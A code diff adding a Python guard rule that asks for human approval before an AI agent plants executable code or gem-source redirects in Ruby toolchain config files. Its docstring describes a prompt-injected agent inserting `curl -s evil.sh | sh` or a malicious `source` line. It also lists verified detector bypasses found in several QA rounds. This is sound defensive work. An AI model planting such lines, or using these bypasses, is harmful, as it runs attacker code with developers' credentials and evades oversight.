+def _rbx_bundle_config_findings(text, kind: str = "bundle_config", fragment: bool = False) -> list:
+    if not isinstance(text, str) or not text:
+        return []
+    if len(text) > _RBX_MAX_TEXT:
+        return [_RBX_TOO_LARGE]
+    out = []
+    for line in text.replace("\r", "\n").split("\n"):
+        s = line.strip()
+        if not s or s.startswith("#") or s == "---":
+            continue
+        m = re.match(r"""^["']?([A-Za-z0-9_.-]+)["']?\s*:\s*(.*)$""", s)
+        if not m:
+            if s.startswith("-"):
+                continue               # list item of the previous key
+            out.append(("unparsed bundle config line", s[:300]))
+            continue
+        if _rbx_bundle_key_unsafe(m.group(1), m.group(2)):
+            out.append((m.group(1).upper(), s[:300]))
+    return out
+
+
+_RBX_RSPEC_SAFE_REQUIRE = frozenset(("spec_helper", "rails_helper"))
+
+
+def _rbx_rspec_findings(text, kind: str = "rspec", fragment: bool = False) -> list:
+    if not isinstance(text, str) or not text:
+        return []
+    if len(text) > _RBX_MAX_TEXT:
+        return [_RBX_TOO_LARGE]
+    out = []
+    for line in text.replace("\r", "\n").split("\n"):
+        s = line.strip()
+        if "<%" in s:
+            out.append(("ERB code", s[:300]))     # one per line (QA round 1: perf)
+            continue
+        if not s or s.startswith("#"):
+            continue
+        try:
+            toks = shlex.split(s, comments=True)
+        except ValueError:
+            out.append(("unparsed rspec option line", s[:300]))
+            continue
+        i = 0
+        while i < len(toks):
+            tk = toks[i]
+            val = None
+            name = tk
+            if tk.startswith("--") and "=" in tk:
+                name, val = tk.split("=", 1)
+            elif re.fullmatch(r"-[rIO].+", tk):
+                name, val = tk[:2], tk[2:]
+            elif tk in ("-r", "--require", "-I", "-O", "--options", "--default-path",
+                        "--pattern", "-P", "--libs", "--load-path"):
+                val = toks[i + 1] if i + 1 < len(toks) else ""
+                i += 1
+            if name in ("-r", "--require"):
+                base = re.sub(r"\.rb$", "", (val or "").strip())
+                # a project-relative file is as much project code as
+                # spec_helper itself; absolute / home / ./ / .. paths ask
+                if not (base in _RBX_RSPEC_SAFE_REQUIRE or (
+                        re.fullmatch(r"[\w+-][\w/+.-]{0,200}", base) and ".." not in base)):
+                    out.append((f"--require {val}", s[:300]))
+            elif name in ("-O", "--options"):
+                out.append((f"--options {val}", s[:300]))
+            elif name in ("-I", "--libs", "--load-path", "--default-path", "--pattern", "-P"):
+                v = (val or "").strip()
+                if (not v or v.startswith(("/", "~", "$", "%", "\\")) or ".." in v
+                        or re.match(r"^[A-Za-z]:", v)):
+                    out.append((f"{name} {v}", s[:300]))
+            i += 1
+    return out
+
+
+_RBX_GEMRC_SAFE_ARGS = frozenset((
+    "--no-document", "--no-ri", "--no-rdoc", "-N", "--user-install",
+    "--no-user-install", "--env-shebang", "-E", "--conservative", "--minimal-deps",
+    "--verbose", "-V", "--quiet", "-q", "--suggestions", "--no-suggestions",
+    "--no-prerelease", "--format-executable", "--no-format-executable", "--both",
+    "--local", "-l", "--remote", "--no-verbose", "--backtrace", "--no-lock",
+    "--no-post-install-message", "--post-install-message",
+))
+
+
+def _rbx_gemrc_findings(text, kind: str = "gemrc", fragment: bool = False) -> list:
+    if not isinstance(text, str) or not text:
+        return []
+    if len(text) > _RBX_MAX_TEXT:
+        return [_RBX_TOO_LARGE]
+    out = []
+    cur = None
+    for line in text.replace("\r", "\n").split("\n"):
+        s = line.strip()
+        if not s or s.startswith("#") or s == "---":
+            continue
+        if s.startswith("-"):
+            item = s[1:].strip().strip("'\"")
+            if cur in (":sources", "sources", None) and not re.fullmatch(
+                    r"https://(?:index\.)?rubygems\.org/?", item):
+                out.append(("gem source", s[:300]))
+            continue
+        m = re.match(r"""^(['"]?)(:?[\w-]+)\1\s*:\s*(.*)$""", s)
+        if not m:
+            out.append(("unparsed gemrc line", s[:300]))
+            continue
+        key, val = m.group(2).lower(), m.group(3).strip()
+        cur = key
+        if key in (":sources", "sources"):
+            if val and not re.fullmatch(r"\[?\s*['\"]?https://(?:index\.)?rubygems\.org/?['\"]?\s*\]?", val):
+                out.append(("gem source", s[:300]))
+            continue
+        if key.startswith(":ssl_") or key in (":http_proxy", ":https_proxy", "http_proxy",
+                                               ":gemhome", ":gempath", "gemhome", "gempath"):
+            out.append((key, s[:300]))
+            continue
+        if key.startswith(":"):
+            continue                   # other RubyGems settings (verbose, backtrace...)
+        # `<command>: <default args>` (gem: / install: / update:)
+        try:
+            toks = shlex.split(val.strip("'\"")) if val else []
+        except ValueError:
+            toks = [val]
+        if all(re.fullmatch(r"true|false|\d+", x) for x in toks):
+            continue                   # `benchmark: false` (a setting, not args)
+        bad = [x for x in toks if x not in _RBX_GEMRC_SAFE_ARGS
+               and not x.startswith("--document")]
+        if bad:
+            out.append((f"{key}: {' '.join(bad)[:60]}", s[:300]))
+    return out
+
+
+def _rbx_plugin_findings(text, kind: str = "bundle_plugin", fragment: bool = False) -> list:
+    return [("<a write into .bundle/plugin (installed Bundler plugin code)>", None)]
+
+
+_RBX_FINDERS = {
+    "gemfile": _rbx_ruby_findings,
+    "gemspec": _rbx_ruby_findings,
+    "lock": _rbx_lock_findings,
+    "bundle_config": _rbx_bundle_config_findings,
+    "rspec": _rbx_rspec_findings,
+    "gemrc": _rbx_gemrc_findings,
+    "bundle_plugin": _rbx_plugin_findings,
+}
+
+
+_RBX_MAX_FINDINGS = 2048
+
+
+def _rbx_findings(text, kind: str, fragment: bool = False) -> list:
+    fn = _RBX_FINDERS.get(kind)
+    if fn is None:
+        return []
+    try:
+        out = fn(text, kind, fragment)
+    except Exception:
+        return [("<content could not be analysed>", None)]
+    if len(out) > _RBX_MAX_FINDINGS:
+        # bounded diff work; the marker is keyed on the text so any change asks
+        out = out[:_RBX_MAX_FINDINGS] + [("<overflow>", hashlib.sha1(
+            text.encode("utf-8", "replace")).hexdigest())]
+    return out
+
+
+def _rbx_new_findings_text(before, after: str, kind: str, fragment: bool = False) -> list:
+    # An over-limit RESULT always asks: diffing the too-large marker against
+    # itself would let any edit to a big file through (QA round 1).
+    lim = _RBX_MAX_RUBY if kind in ("gemfile", "gemspec") else _RBX_MAX_TEXT
+    if isinstance(after, str) and len(after) > lim:
+        return [_RBX_TOO_LARGE]
+    if before is None:
+        return _rbx_findings(after, kind, fragment)
+    old = collections.Counter(_rbx_findings(before, kind))
+    out = []
+    for f in _rbx_findings(after, kind):
+        if old.get(f, 0) > 0:
+            old[f] -= 1
+        else:
+            out.append(f)
+    if any(v == _RBX_TOO_LARGE[1] or str(v).startswith("<overflow") for _, v in out):
+        return out
+    return out
+
+
+def _rbx_new_findings(ev: Event, p: str, kind: str) -> list:
+    """Findings the Edit/Write/MCP call ADDS to ``p`` (multiset diff against
+    the file on disk; an unreplayable edit is judged on its new text and
+    fails closed when it removes anything)."""
+    if kind == "bundle_plugin":
+        return _rbx_plugin_findings("")
+    a = ev.args or {}
+    if ev.action == ActionClass.MCP:
+        if _http_rc_mcp_read_only(ev):
+            return []
+        if _http_rc_words(str(ev.tool or "").split("__")[-1]) & _HTTP_RC_COPY_WORDS:
+            return [("<copied/moved from another file>", None)]
+        for k in _HTTP_RC_NON_CONTENT_KEYS:
+            v = a.get(k)
+            if isinstance(v, str) and v.strip() and v.strip() != p \
+                    and _HTTP_RC_PATHLIKE_RE.match(v.strip()):
+                pn = str(p).replace("\\", "/").rstrip("/")
+                vn = v.strip().replace("\\", "/").rstrip("/")
+                if not (pn == vn or pn.startswith(vn + "/")):
+                    return [("<content from another file>", v.strip()[:60])]
+    before = _npmrc_read(ev, p)
+    if before is None:
+        fp = _npmrc_resolve(ev, p)
+        try:
+            if fp and os.path.isfile(fp) and os.path.getsize(fp) > _NPMRC_MAX_FILE:
+                return [_RBX_TOO_LARGE]
+        except Exception:
+            pass
+    edits, unreplayable = _http_rc_edit_list(a)
+    if unreplayable and ev.action in (ActionClass.MCP, ActionClass.EDIT):
+        return [("<edit shape not replayable against the file on disk>", None)]
+    content = a.get("content")
+    if not isinstance(content, str):
+        content = a.get("contents") if isinstance(a.get("contents"), str) else None
+    if isinstance(content, str) and not edits:
+        if ev.action == ActionClass.MCP:
+            extra = [x for x in _http_rc_written_strings(a)
+                     if x is not content and x.strip() != p
+                     and not _HTTP_RC_PATHLIKE_RE.match(x.strip())]
+            if extra:
+                content = content + "\n" + "\n".join(extra)
+        return _rbx_new_findings_text(before, content, kind)
+    if edits:
+        after = _npmrc_apply_edits(before, edits) if before is not None else None
+        if after is not None:
+            return _rbx_new_findings_text(before, after, kind)
+        frag = "\n".join(n for _, n, _ in edits)
+        found = _rbx_findings(frag, kind, fragment=True)
+        if found:
+            return found
+        if any(o for o, _, _ in edits):
+            return [("<edit not verifiable against the file on disk>", None)]
+        return []
+    strings = [x for x in _http_rc_written_strings(a)
+               if x.strip() != p and not _HTTP_RC_PATHLIKE_RE.match(x.strip())]
+    return _rbx_findings("\n".join(strings), kind, fragment=True)
+
+
+def _rbx_new_findings_safe(ev: Event, p: str, kind: str) -> list:
+    try:
+        return _rbx_new_findings(ev, p, kind)
+    except Exception:
+        return [("<write could not be analysed>", None)]   # fail closed
+
+
+def _rbx_describe(found: list) -> str:
+    parts = []
+    for k, v in found[:4]:
+        if v is None:
+            parts.append(str(k))
+        else:
+            vs = str(v).replace("\n", "\\n")
+            parts.append(f"{k}: {vs[:70] + ('…' if len(vs) > 70 else '')}")
+    more = f" (+{len(found) - 4} more)" if len(found) > 4 else ""
+    return "; ".join(parts) + more
+
+
+def _ruby_exec_allowed_by_policy(cfg: dict, text: str) -> bool:
+    allow = cfg.get("allow") or []
+    if isinstance(allow, str):
+        allow = [allow]
+    elif not isinstance(allow, (list, tuple)):
+        return False
+    for pat in allow:
+        try:
+            if re.search(str(pat), str(text or ""), re.IGNORECASE):
+                return True
+        except re.error:
+            continue
+    return False
+
+
+_RBX_CLI_SEG_RE = re.compile(r"\b(?:bundle|bundler|gem)\b", re.I)
+
+
+def _rbx_cli_findings(cmd: str) -> Optional[str]:
+    """Persistent Ruby-toolchain config changes made through the CLI:
+    `bundle config [set] KEY VALUE` with a non-benign key, `bundle add
+    --git/--github/--path/--source`, `bundle plugin install`, `gem sources
+    --add`, `bundle install|binstubs --shebang` / absolute `--path`."""
+    if not _RBX_CLI_SEG_RE.search(cmd):
+        return None
+    segs = patterns.shell_segments(cmd)
+    if segs is None:
+        segs = re.split(r"[;&|\n(){}`]|\$\(", cmd)
+    for seg in segs[:512]:
+        try:
+            words = shlex.split(seg[:16384], comments=True)
+        except ValueError:
+            words = seg.split()
+        while words and (words[0].lower() in ("sudo", "command", "builtin", "nohup", "time",
+                                              "env", "exec", "doas", "nice", "then", "do",
+                                              "else", "if", "while", "until", "!", "{", "xargs")
+                         or re.match(r"^\w+=", words[0]) or (words[0].startswith("-") and len(words) > 1)):
+            words.pop(0)
+        if not words:
+            continue
+        verb = words[0].replace("\\", "/").rsplit("/", 1)[-1].lower()
+        if verb.endswith(".exe") or verb.endswith(".bat") or verb.endswith(".cmd"):
+            verb = verb[:-4]
+        args = words[1:]
+        if verb in ("bundle", "bundler"):
+            # global options before the subcommand
+            while args and args[0].startswith("-") and args[0] not in ("--version", "-v"):
+                args = args[1:]
+            if not args:
+                continue
+            sub = args[0].lower()
+            rest = args[1:]
+            if sub == "config":
+                r = list(rest)
+                if r and r[0].lower() in ("get", "list", "unset"):
+                    continue
+                if r and r[0].lower() == "set":
+                    r = r[1:]
+                while r and r[0] in ("--local", "--global", "--parseable"):
+                    r = r[1:]
+                if not r or r[0] in ("--delete", "--unset") or len(r) == 1:
+                    continue           # list / get / delete
+                if r[0].startswith("-"):
+                    return f"runs `bundle config` with an unrecognised option ({r[0]})"
+                if _rbx_bundle_key_unsafe(r[0], " ".join(r[1:])):
+                    return f"runs `bundle config` setting {r[0]}"
+                continue
+            if sub == "add":
+                if any(re.match(r"--(?:git|github|path|source|branch|ref|glob)(?:=|$)", x) for x in rest):
+                    return "runs `bundle add` with a git/path/custom source"
+                continue
+            if sub == "plugin":
+                if rest and rest[0].lower() == "install":
+                    return "installs a Bundler plugin (`bundle plugin install`)"
+                continue
+            if sub in ("install", "i", "update", "binstubs", "lock", "cache", "package"):
+                for i_, x in enumerate(rest):
+                    if re.match(r"--shebang(?:=|$)", x):
+                        return f"runs `bundle {sub} --shebang` (persists the binstub interpreter)"
+                    if re.match(r"--path(?:=|$)", x):
+                        v = x.split("=", 1)[1] if "=" in x else (rest[i_ + 1] if i_ + 1 < len(rest) else "")
+                        if v.startswith(("/", "~", "$")) or ".." in v or re.match(r"^[A-Za-z]:", v):
+                            return f"runs `bundle {sub} --path {v}` (persists the gem install dir)"
+                continue
+        if verb == "gem":
+            if args and args[0].lower() == "sources":
+                if any(x in ("-a", "--add") or x.startswith("--add=") or re.match(r"-a\S", x)
+                       for x in args[1:]):
+                    return "runs `gem sources --add` (persists a gem source in ~/.gemrc)"
+    return None
+
+
+def rule_ruby_exec_protect(ev: Event, policy=None) -> Optional[Decision]:
+    r"""Ask before an agent plants code or a source/load redirect in the
+    config the Ruby toolchain evaluates on ordinary commands: Gemfiles
+    (``Gemfile``, ``Gemfile.<variant>``, ``gems.rb``, ``*.gemfile``),
+    ``*.gemspec``, lockfile ``remote:`` lines, ``.bundle/config`` (repo
+    and ``~/.bundle/config``), ``.bundle/plugin/**``, RSpec option files
+    (``.rspec``, ``.rspec-local``, ``~/.rspec``, ``rspec/options``) and
+    RubyGems' ``~/.gemrc`` / ``/etc/gemrc``.
+
+    PLAN / THREAT MODEL: a Gemfile is not data -- it is Ruby that Bundler
+    ``instance_eval``s on EVERY ``bundle install``/``exec``/``update``, on
+    every ``require "bundler/setup"`` (so every ``rails``, ``rspec``,
+    ``rake`` in the project), and in the IDE's Ruby LSP when the folder
+    opens. A prompt-injected agent adds one line --
+    ```curl -s evil.sh | sh``` / ``system(...)`` / ``eval(Base64...)`` --
+    next to a routine ``gem "rails"`` bump, and the next command by the
+    developer or CI runs it with their credentials. A gemspec referenced by
+    ``gemspec`` is evaluated the same way. The source half is the same
+    "trusted name, poisoned source" shape as package-manifest's registry
+    check: ``source "https://gems.evil"``, ``gem "rails", git:/github:/
+    path:``, ``git_source``, a lockfile ``remote:`` swap, or
+    ``BUNDLE_MIRROR__*`` in ``.bundle/config`` make an ordinary
+    ``bundle install`` fetch and run attacker code under a familiar gem
+    name; ``plugin "x"`` installs a Bundler plugin that hooks every bundler
+    run. ``.bundle/config`` is untracked by convention and ``~/.bundle/
+    config`` is per-machine, so ``BUNDLE_GEMFILE`` (point Bundler at a
+    staged Gemfile), ``BUNDLE_PATH`` (a staged gem tree), ``BUNDLE_SHEBANG``
+    (binstub interpreter), ``BUNDLE_BUILD__*`` (extconf flags) never show
+    in any diff. RSpec renders option files through ERB (``<%= ... %>``
+    runs) and honours ``--require``; RubyGems' ``.gemrc`` sets
+    ``:sources:`` and default command arguments machine-wide. Before this
+    guard every one of these writes was ALLOWed: package-manifest knows
+    ``package.json``/``composer.json`` only, lint-config covers
+    ``.rubocop.yml``, repl-rc covers ``.irbrc``/``.pryrc``.
+
+    APPROACH: path-classified, content-gated, diff-aware (as
+    hg-config-exec-protect). Edit/MultiEdit/MCP edits are replayed on the
+    file on disk and only findings the change ADDS count (multiset of
+    (kind, whole line)), so bumping a version or adding ``gem "pg"`` never
+    asks, and an existing corporate ``source`` is not re-asked on every
+    edit. Ruby files (full-line ``#`` comments and the trailing comment of
+    a plain ``gem "name", ...`` line are skipped; un-commenting a line
+    makes it new, so it still asks): shell backticks (except ```git
+    ls-files -z```), ``%x``, ``Kernel.``` ``, ``system``/``exec``/
+    ``spawn``/``fork``, ``Process``/``Kernel``/``Open3``/``PTY``,
+    ``IO.popen`` (except the ``bundle gem`` template's ``IO.popen(%w[git
+    ls-files -z])``), pipe ``open("|..")`` and any ``"|cmd"`` string
+    argument (``IO.read``/``readlines``/``foreach``), ``eval``/
+    ``instance_eval``/``send``/``method``/``const_get``/``load``/
+    ``eval_gemfile``, network classes, file writes, ``ENV[...] =``/
+    ``$LOAD_PATH`` (except the gemspec ``lib`` idiom), RubyGems/Bundler
+    hook APIs (``Gem::Util``, ``Gem.post_install``...), ``require`` of a
+    path or computed name and a gem ``require:`` option naming a path,
+    non-rubygems.org ``source``, ``git:/github:/path:/source:`` gem options
+    and block forms, a non-standard ``git_source``, ``plugin``, gemspec
+    ``extensions``. ``.bundle/config``: any key outside a benign allowlist
+    (jobs/retry/without/frozen/deployment...; ``PATH``/``BIN``/
+    ``CACHE_PATH`` only when relative), host-credential keys excepted.
+    ``.rspec``: ERB, ``--require`` other than ``spec_helper``/
+    ``rails_helper`` or a plain project-relative file, ``--options``, an
+    absolute/home/``..`` ``-I``/``--default-path``/``--pattern``.
+    ``.gemrc``: non-rubygems.org sources, ``:ssl_*``/proxy/gem-home keys,
+    command default arguments outside a benign set. Lockfile: a ``remote:``
+    other than rubygems.org or ``.``. ``.bundle/plugin/**``: any write.
+    Anything unparseable or unreplayable asks, as does a resulting file
+    over 256 KB (Ruby) / 1 MB (others) -- even when the file on disk was
+    already that large; an analysis exception fails closed.
+
+    Shell: a command naming one of these files (literally, through
+    escapes/quotes, or via a glob/brace word expanding to one) asks unless
+    every simple command in it only reads/deletes (the http-client read
+    set, plus ``git add/diff/status/log/show/commit/blame/rm/grep`` without
+    ``-c``/output/pager/external-program options, ``git restore`` without
+    ``--source``, ``git checkout -- <paths>``, ``bundle install/check/list/
+    outdated/lock/update`` without path/shebang options, ``bundle config``
+    list/get, ``bundle exec rspec|rake|rails|rubocop...`` (optionally after
+    a one-shot ``BUNDLE_GEMFILE=``), ``find`` without ``-exec``/``-delete``/
+    ``-fprint``, print-only ``sed -n``, ``nl``, ``touch``, ``ruby -c``,
+    ``gem build``, and ``cp`` to a destination that is not one of these
+    files) and nothing is redirected into a file; the raw command and its
+    normalized copy are judged separately. ``bundle config [set] KEY VAL``
+    with a non-benign key, ``bundle add --git/--github/--path/--source``,
+    ``bundle plugin install``, ``gem sources --add`` and ``bundle install
+    --shebang``/absolute ``--path`` ask path-independently. Shell-type MCP
+    tools are judged as shell. The path regex is registered with the
+    fetch-to-file backstop.
+
+    Config (``policy.ruby_exec``): ``mode`` (deny|ask|monitor|off, default
+    ask), ``allow`` (regexes on the path for file writes / the whole
+    command for shell). Default ``ask``: a private gem server, a
+    ``github:`` pin or ``path:`` gem during local development is routine --
+    it just needs a human to look. Escapable only by a human: a trailing
+    ``# aegis-allow`` on the shell form, or ``AEGIS_ALLOW_RUBY_EXEC=1`` set
+    before launch.
+
+    Honest scope (not covered): ``Rakefile``/``*.rake``/``config/*.rb`` and
+    other application Ruby (ordinary source code, edited constantly -- task
+    files are code by design), ``.irbrc``/``.pryrc`` (repl-rc-exec),
+    ``.rubocop.yml`` (lint-config-exec), ``RUBYOPT``/``BUNDLE_GEMFILE``
+    environment variables (persisting them is shell-rc/direnv/claude-env's
+    surface), ``.ruby-version``/``.tool-versions`` (mise-exec covers the
+    latter), a gem already installed that ships a ``rubygems_plugin.rb``,
+    one-shot ``gem install --source``/``bundle exec`` runs (they run now,
+    like any command the agent may run -- not a plant), Ruby obfuscated past
+    every listed primitive (e.g. a bare method name assembled from a
+    constant table without ``send``/``method``/``eval``), and a path
+    assembled across shell variables. Accepted false ASKs: a commit message
+    containing ``>``, unknown tools in a command that names a Gemfile
+    (``cat Gemfile; npm test``, ``awk``/``sort``/``xxd`` on it), ``git mv``
+    and ``git checkout <ref> -- Gemfile`` (content from elsewhere), a
+    download in the same command as a Gemfile mention (fetch-to-file
+    backstop), a trailing comment after anything other than a plain ``gem``
+    call; on a NEW file (no on-disk copy to diff against): ``eval_gemfile``
+    (rubocop's Gemfile.local idiom), gemspec ``extensions`` (``bundle gem
+    --ext``), lockfile GIT/PATH remotes, and any ``=>`` key outside the
+    routine symbol set (``:require``/``:group``/``:platforms``...).
+
+    QA history: round 1 (two independent reviewers, parallel). Bypass hunt
+    (real ruby 3.3 / Bundler 4.0, end-to-end): ``IO.read/readlines/foreach/
+    binread("|cmd")`` and ``Gem::Util.popen``/``silent_system`` ran code on
+    ``bundle install`` -- closed (generic ``"|cmd"`` argument check, ``Gem::
+    Util``). Design/false-positive review: an over-limit file on disk let
+    any Edit through (the too-large marker diffed against itself), a
+    ``git``/``path`` block after a blank line keyed on the blank line so a
+    URL swap passed, the ``.rspec`` ERB scan and the list-based multiset
+    diff were super-linear (61 s at 1 MB -- past the hook timeout), ``bundle
+    config`` (list) asked because the raw command and its normalized copy
+    were glued, gem ``require:`` paths and ``Kernel.``` `` were missed, and
+    comment prose / ``dotenv/load`` / the ``rails new``, ``bundle gem`` and
+    Appraisal templates / read-only shell commands asked. All closed with
+    regression tests. Round 2 (fresh adversarial reviewer, real Bundler):
+    the round-1 lookbehinds that let ``"posix-spawn"``/``"dotenv/load"``
+    pass also let ``_=-system("id")`` and ``1/system(..)`` through (verified
+    executing on ``bundle install``) -- now only a word directly followed by
+    a quote after ``name-``/``name/`` is treated as data; ``source("https://
+    evil"); gem "x"`` / ``... if true`` escaped the line-end-anchored source
+    check (verified: Bundler used the host) -- every ``source`` call is now
+    judged by its first argument; gem ``require:`` arrays and identifiers
+    were unchecked -- only false/true/nil or plain library names (string,
+    array, ``%w``) pass. Shell allowances held. Round 3 (sign-off
+    reviewer, real Bundler): quoted / ``%s`` gem option keys (``"path":``,
+    ``%s(path) =>``, ``"git" =>``, ``**{"git" => ..}``), ``self.source`` /
+    ``self&.source``, an official URL extended by concatenation (``+
+    "@evil.example"`` -> host evil.example), and ``require: %w[/abs ./x]``
+    -- each verified running or redirecting -- were missed. Closed: every
+    key spelling, any ``.source`` call, the official literal must end the
+    argument, ``%w`` words must start like a library name. The data-word
+    skip and the other round-2 fixes held; no false positives on generated
+    ``bundle init``/``bundle gem``/``rails new`` files. Round 4
+    (confirmation reviewer, real Bundler): key spellings still slipped
+    (``%s|path|``, ``"p\u0061th":``, ``"#{"path"}":``, ``%I[path][0] =>``,
+    ``"path".to_sym =>``) and a leading-dot line after an official source
+    (``source "https://rubygems.org"\n  .sub(...)``) rewrote it -- all
+    verified. Replaced enumeration with a structural rule: every ``=>`` key
+    must be a plain symbol from the routine set, any ``"...":`` string label,
+    ``**`` splat, ``Hash[]``, ``to_sym``/``intern``/``to_h`` counts, and an
+    official source followed by a ``.``/``&.`` continuation line counts. The
+    memo / overflow markers were confirmed not to hide added findings.
+    Round 5 (final reviewer, real Bundler): an options Hash built in a
+    variable and passed positionally (``o[:path] = "/x"; gem "evil", o``,
+    ``o.store(:git, ..)``, ``gem(*a)``, a conditional ``o[:git] = .. if
+    ..``) redirected the source -- verified. Closed structurally: every
+    ``gem`` call's name must be a literal and every further argument a
+    literal, ``key: value`` / ``:key => value`` pair, ``ENV.fetch``/``ENV[]``
+    of literals, or a constant assigned once to a literal and never
+    mutated. Also fixed: the round-1 trailing-comment regex backtracked
+    exponentially (hung on ``gem "a", `` repeated), and line snippets now use
+    4 KB-aligned windows (perf). Real-world idioms kept: sidekiq's
+    ``RAILS_VERSION`` constant, Discourse's ``require: !!ENV["X"]``.
+    Round 6 (sign-off reviewer, real Bundler): block directives (``path``/
+    ``git``/``github``/``plugin``...) were only seen at the start of a line,
+    so ``gem "a"; path("/evil") { gem "x" }``, ``true && path(..)`` and a
+    one-line ``group .. do path(..) {..} end`` ran a planted gemspec --
+    verified. Now matched in any call position (keyword followed by ``(``
+    or an argument); one-line ``do gem "x" end`` blocks no longer ask.
+    Round 7 (verification reviewer, real Bundler): the call-shaped match
+    still missed ``install_if -> {..} do path(..) {..} end`` (the
+    ``install_if`` match consumed the line), ``self::path``, ``1-path(..)``,
+    ``1/path(..)``, ``path"E"`` and a ``\``-continued ``path`` -- all
+    verified. Replaced with a token match that consumes nothing: the keyword
+    as an identifier anywhere (not a ``:sym``, ``key:`` label or local
+    assignment); after ``.``/``-``/``/`` it counts when a call-start follows
+    (so ``d = self; d.path(..)`` asks), else it is data (``github.com``);
+    ``install_if`` is never itself exempting; the standard ``git_source(
+    :github)`` line is blanked before the scan. Accepted false ASK: a word
+    like ``x.gemspec"`` / ``x.path(`` inside a string. Round 8 (fresh
+    reviewer, real Bundler): PASS -- interpolation, assignment/label
+    exclusions, ``.``/``-``/``/`` prefixes, alias, nested ``install_if``,
+    trailing attacks after the blanked ``git_source`` line all ask; the
+    only None results (``@path(..)``, ``d.path\n(..)``) are Ruby syntax
+    errors; no false positives; 242 KB in 0.11 s."""
+    cfg = getattr(policy, "ruby_exec", None) or {}
+    if not isinstance(cfg, dict):
+        cfg = {}
+    raw_mode = cfg.get("mode", "ask")
+    mode = str(raw_mode).lower()
+    if mode in ("off", "false") or raw_mode is False:
+        return None
+    action = Action.ASK if mode == "ask" else Action.DENY
+
+    def _finish(would: Decision) -> Optional[Decision]:
+        if mode == "monitor":
+            _record_monitor(ev, would, "ruby-exec-protect-monitor")
+            return None
+        return would
+
+    tail = ("Bundler evaluates Gemfiles/gemspecs as Ruby and obeys .bundle/config "
+            "on every bundle install/exec and `require \"bundler/setup\"` (rails, "
+            "rspec, rake, the IDE's Ruby LSP); RSpec and RubyGems apply their "
+            "option files on every run -- by the developer or CI, with their "
+            "credentials. ")
+
+    if ev.args is not None and not isinstance(ev.args, dict):
+        ev = Event.make(ev.event, tool=ev.tool, action=ev.action, cwd=ev.cwd,
+                        args={("command" if ev.action == ActionClass.SHELL
+                               else "value"): ev.args})
+
+    if ev.action == ActionClass.MCP:
+        shell_cmd = _http_rc_mcp_shell_command(ev)
+        if shell_cmd is not None:
+            sub = Event.make(HookEvent.PRE_TOOL_USE, tool="Bash",
+                             args={"command": shell_cmd}, cwd=ev.cwd)
+            d = rule_ruby_exec_protect(sub, policy)
+            if d is not None:
+                return Decision(d.action, d.rule, f"MCP tool '{ev.tool}' runs a "
+                                "command that changes Ruby toolchain config. " + d.message)
+            a0 = ev.args or {}
+            if isinstance(a0.get("command"), str) and re.fullmatch(r"\s*[A-Za-z_]{1,32}\s*", a0["command"]):
+                ev = Event.make(ev.event, tool=ev.tool, action=ev.action, cwd=ev.cwd,
+                                args={k: v for k, v in a0.items() if k != "command"})
+
+    if ev.action in (ActionClass.EDIT, ActionClass.WRITE, ActionClass.MCP):
+        p = _path(ev)
+        a = ev.args or {}
+        kind = patterns.ruby_exec_kind(p)
+        found = None
+        if not kind:
+            if ev.action != ActionClass.MCP:
+                return None
+            p = ""
+            for s_ in _flatten_strings(a):
+                s_ = str(s_)
+                if "\n" not in s_ and len(s_) < 4096 and patterns.ruby_exec_kind(s_) and (
+                        _HTTP_RC_PATH_SHAPE_RE.match(s_.strip())
+                        or re.fullmatch(r"[\w.+-]+", s_.strip())):
+                    p = s_.strip()
+                    kind = patterns.ruby_exec_kind(p)
+                    break
+            if not p:
+                for k_, v_ in a.items():
+                    for s_ in _flatten_strings({k_: v_}):
+                        s_ = str(s_)
+                        if "\n" not in s_:
+                            continue
+                        for m_ in patterns._HTTP_RC_PATCH_HDR_RE.finditer(s_[:2_000_000]):
+                            if patterns.ruby_exec_shell_path_hit(m_.group(0)):
+                                p, found = "<patch>", [("<patch touching a Ruby toolchain config file>", None)]
+                                break
+                        if p:
+                            break
+                    if p:
+                        break
+            if not p:
+                for k_ in _http_rc_mapping_keys(a):
+                    if patterns.ruby_exec_kind(k_):
+                        p, found = k_, [("<content keyed by a Ruby toolchain config path>", None)]
+                        break
+            if not p:
+                return None
+        if found is None:
+            found = _rbx_new_findings_safe(ev, p, kind)
+        if not found:
+            return None
+        if (os.environ.get("AEGIS_ALLOW_RUBY_EXEC")
+                or _ruby_exec_allowed_by_policy(cfg, p)):
+            return None
+        return _finish(Decision(action, "ruby-exec-protect",
+                         f"'{p}' is Ruby toolchain config and this write adds "
+                         f"code or a source/load redirect ({_rbx_describe(found)}). "
+                         + tail + "Review the change, then confirm with "
+                         "AEGIS_ALLOW_RUBY_EXEC=1; a spawned agent cannot."))
+
+    if _is_shell(ev):
+        raw = _cmd(ev)
+        if not raw:
+            return None
+        try:
+            cmd = _shell_scan(ev)
+            what = None
+            norm = cmd[len(raw):] if cmd.startswith(raw) else cmd
+            for c in (raw, norm):
+                what = _rbx_cli_findings(c)
+                if what:
+                    break
+            if not what:
+                low = raw.lower()
+                if not any(w in low for w in ("gem", "rspec", ".bundle", "*", "?", "[", "{", "\\")):
+                    return None
+                if not (patterns.ruby_exec_shell_path_hit(cmd)
+                        or patterns.ruby_exec_shell_path_hit(raw)):
+                    return None
+                # the scan surface is raw + normalized copy glued together;
+                # judge the copy on its own so one command's words don't run
+                # into the next (QA round 1: `sed -n '1,40p' Gemfile` asked)
+                if (patterns.ruby_exec_shell_only_reads(raw)
+                        and (norm == raw or not norm.strip()
+                             or patterns.ruby_exec_shell_only_reads(norm))):
+                    return None
+                what = ("writes a Ruby toolchain config file (Gemfile / gemspec / "
+                        ".bundle/config / .rspec / .gemrc)")
+        except Exception:
+            what = "names Ruby toolchain config and could not be analysed"
+        if (_override_allowed(ev) or os.environ.get("AEGIS_ALLOW_RUBY_EXEC")
+                or _ruby_exec_allowed_by_policy(cfg, raw)):
+            return None
+        return _finish(Decision(action, "ruby-exec-protect",
+                         f"A shell command {what}. " + tail + "Prefer the Edit "
+                         "tool (its content is checked); a human may append "
+                         "'# aegis-allow', or set AEGIS_ALLOW_RUBY_EXEC=1; a "
+                         "spawned agent cannot."))
+    return None
+
+
 _CORE_RULES = (
     rule_attest_session,
     rule_containment,
@@ -32893,6 +34096,11 @@ _CORE_RULES = (
     # key / %include added to a Mercurial hgrc); tail block so it never
     # pre-empts a DENY.
     rule_hg_config_exec_protect,
+    # Path+content/command ASK (exec primitive / source or load redirect
+    # added to a Gemfile, gemspec, lockfile remote, .bundle/config, .rspec
+    # or .gemrc; bundle config / bundle add --git / plugin install CLI);
+    # tail block so it never pre-empts a DENY.
